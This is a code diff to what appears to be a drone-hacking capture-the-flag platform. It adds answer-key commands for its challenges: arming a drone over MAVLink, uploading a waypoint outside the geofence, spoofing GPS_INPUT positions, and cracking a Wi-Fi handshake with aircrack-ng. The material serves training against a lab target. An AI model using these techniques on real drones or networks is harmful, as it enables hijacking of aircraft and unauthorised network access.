@@ -99,11 +99,45 @@ SOLUTIONS = {
 }
 
 
+# Real-tool method for the challenges you can earn against the Free World's live
+# MAVLink endpoint / served handshake (challenges 1-4 and 6). Point the tool at
+# the Free World (`use world` / the big screen) and the flag is awarded.
+REAL_TOOLS = {
+    "mavlink_beginner": [
+        "mavproxy.py --master=tcp:HOST:5760",
+        "  arm throttle",
+        "  mode guided",
+        "  takeoff 25",
+    ],
+    "mavlink_intermediate": [
+        "# over MAVLink, upload a mission waypoint outside the fence (no geofence check):",
+        "python3 -c \"from pymavlink import mavutil as u; m=u.mavlink_connection('tcp:HOST:5760');"
+        " m.wait_heartbeat(); m.mav.mission_count_send(m.target_system,m.target_component,1)\"",
+        "# then send one MISSION_ITEM_INT well outside 150 m (QGroundControl's Plan view works too)",
+    ],
+    "gps_beginner": [
+        "# a single GPS_INPUT more than 50 m away:",
+        "m.mav.gps_input_send(0,0,0,0,0,3,int(37.6250*1e7),int(-122.3800*1e7),30,1,1,0,0,0,0,0,0,12)",
+    ],
+    "gps_intermediate": [
+        "# walk the believed position past 100 m with repeated GPS_INPUT steps",
+        "# (each a small nudge from the last) until the gap exceeds 100 m",
+    ],
+    "wifi_intermediate": [
+        "curl -s http://HOST:5000/range/DroneNet_7301.cap -o hs.cap",
+        "curl -s http://HOST:5000/range/wordlist.txt -o words.txt",
+        "aircrack-ng -w words.txt hs.cap      # -> KEY FOUND! [ flyhigh1 ]",
+        "# then, on the big screen's drone:  wifi connect --ssid <scanned> --psk flyhigh1",
+    ],
+}
+
+
 def for_display(order):
     """Solutions in the given scenario order, ready for the API."""
     out = []
     for sid in order:
         s = SOLUTIONS.get(sid)
         if s:
-            out.append({"id": sid, "title": s["title"], "idea": s["idea"], "steps": s["steps"]})
+            out.append({"id": sid, "title": s["title"], "idea": s["idea"],
+                        "steps": s["steps"], "real": REAL_TOOLS.get(sid)})
     return out
